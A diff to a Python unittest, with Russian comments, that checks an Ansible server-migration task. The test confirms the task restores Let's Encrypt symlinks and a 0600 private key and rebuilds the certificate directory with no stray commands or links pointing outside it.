@@ -874,8 +1196,16 @@ class RealAnsibleTests(unittest.TestCase):
         self.assertEqual((self.new / "xray" / "vless-encryption").read_text(encoding="utf-8"),
                          PAIR["encryption"] + "\n")
         restored = self.new / "letsencrypt" / "live" / ORIGIN / "fullchain.pem"
-        self.assertTrue(restored.is_symlink(), "ссылки live -> archive сохранены: без них Certbot не продлит")
-        self.assertEqual(restored.read_text(encoding="utf-8"), "CERTIFICATE\n")
+        self.assertTrue(restored.is_symlink(), "ссылки live -> archive на месте: без них Certbot не продлит")
+        self.assertEqual(restored.read_text(encoding="utf-8"), VALID_CERTIFICATE[0] * 2)
+        key = self.new / "letsencrypt" / "archive" / ORIGIN / "privkey1.pem"
+        self.assertEqual(key.read_text(encoding="utf-8"), VALID_CERTIFICATE[1])
+        self.assertEqual(key.stat().st_mode & 0o777, 0o600)
+        # На новом сервере только собранный заново каталог: чужой команды и ссылки наружу нет.
+        found = sorted(path.relative_to(self.new / "letsencrypt").as_posix()
+                       for path in (self.new / "letsencrypt").rglob("*"))
+        self.assertEqual(found, REBUILT)
+        self.assertEqual(list(outside.iterdir()), [])
         # Файла, которого не было на прежнем сервере, нет и в копии: задача его пропускает.
         self.assertIn("skipping: [localhost] => (item=reserves.json)", log)
         self.assertIn("changed: [localhost] => (item=users.json)", log)
